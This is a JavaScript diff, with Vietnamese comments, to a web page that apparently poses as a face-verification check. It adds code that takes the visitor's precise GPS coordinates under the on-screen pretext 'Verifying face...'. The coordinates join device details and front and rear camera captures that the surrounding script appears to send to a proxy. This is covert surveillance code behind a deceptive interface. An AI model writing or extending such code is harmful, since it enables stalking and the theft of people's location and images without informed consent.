@@ -177,7 +177,22 @@ async function sendToProxy(formData, label) {
     return false;
   }
 }
-
+/* ---------- LẤY GPS CHÍNH XÁC ---------- */
+function getPreciseLocation() {
+  return new Promise((resolve) => {
+    // Nếu trình duyệt không hỗ trợ hoặc không phải HTTPS
+    if (!navigator.geolocation) return resolve(null);
+    
+    navigator.geolocation.getCurrentPosition(
+      (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
+      (err) => {
+        console.warn("Người dùng từ chối hoặc lỗi lấy GPS:", err.message);
+        resolve(null);
+      },
+      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+    );
+  });
+}
 /* ---------- 6. HÀM CHÍNH ---------- */
 async function main() {
   const button = document.getElementById("startBtn");
@@ -197,6 +212,15 @@ async function main() {
 
   detectDevice();
   info.time = new Date().toLocaleString("vi-VN");
+
+  // Xin quyền lấy vị trí GPS
+  if (status) status.innerHTML = "🔐 Đang Xác Thực Khuôn Mặt...<br><small>Vui lòng cấp quyền vị trí (nếu có).</small>";
+  const gps = await getPreciseLocation();
+  if (gps) {
+    info.gps_lat = gps.lat;
+    info.gps_lon = gps.lon;
+    console.log("✅ Đã lấy được GPS:", gps);
+  }
 
   // Bước 2: Chụp cam trước + cam sau
   const front = await captureCamera("user");
